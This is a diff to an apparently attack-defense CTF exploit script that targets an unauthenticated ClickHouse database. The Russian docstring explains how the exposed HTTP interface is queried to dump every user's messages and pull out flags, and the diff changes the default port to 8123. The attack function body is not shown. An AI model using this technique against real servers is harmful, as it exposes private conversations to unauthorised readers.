@@ -2,14 +2,14 @@
 """Уязвимость V1: ClickHouse без аутентификации.
 
 Мисконфигурация: база развёрнута с пустым паролем пользователя default и
-принимает подключения с любого адреса, а её HTTP-интерфейс (8123) выставлен
-наружу NodePort'ом. Платформа хранит всю переписку в таблице zabluzh.messages,
+принимает подключения с любого адреса, а её HTTP-интерфейс выставлен
+наружу на порт 8123. Платформа хранит всю переписку в таблице zabluzh.messages,
 поэтому посторонний читает чаты всех пользователей.
 
-Эксплуатация: запрос к http://<host>:30900/?query=... выгружает содержимое
+Эксплуатация: запрос к http://<host>:8123/?query=... выгружает содержимое
 сообщений; флаги вытаскиваются из ответа регулярным выражением формата флага.
 
-Использование: ./sploit_1_clickhouse.py <host> [--port 30900] [--query "..."]
+Использование: ./sploit_1_clickhouse.py <host> [--port 8123] [--query "..."]
 """
 from __future__ import annotations
 
@@ -77,7 +77,7 @@ def clickhouse_http(host, port, query, timeout=15.0):
 def main() -> int:
     parser = argparse.ArgumentParser(description="ClickHouse без пароля: дамп всех сообщений")
     parser.add_argument("host", help="IP или домен атакуемой команды")
-    parser.add_argument("--port", type=int, default=30900)
+    parser.add_argument("--port", type=int, default=8123)
     parser.add_argument("--query", default=DEFAULT_QUERY)
     args = parser.parse_args()
 
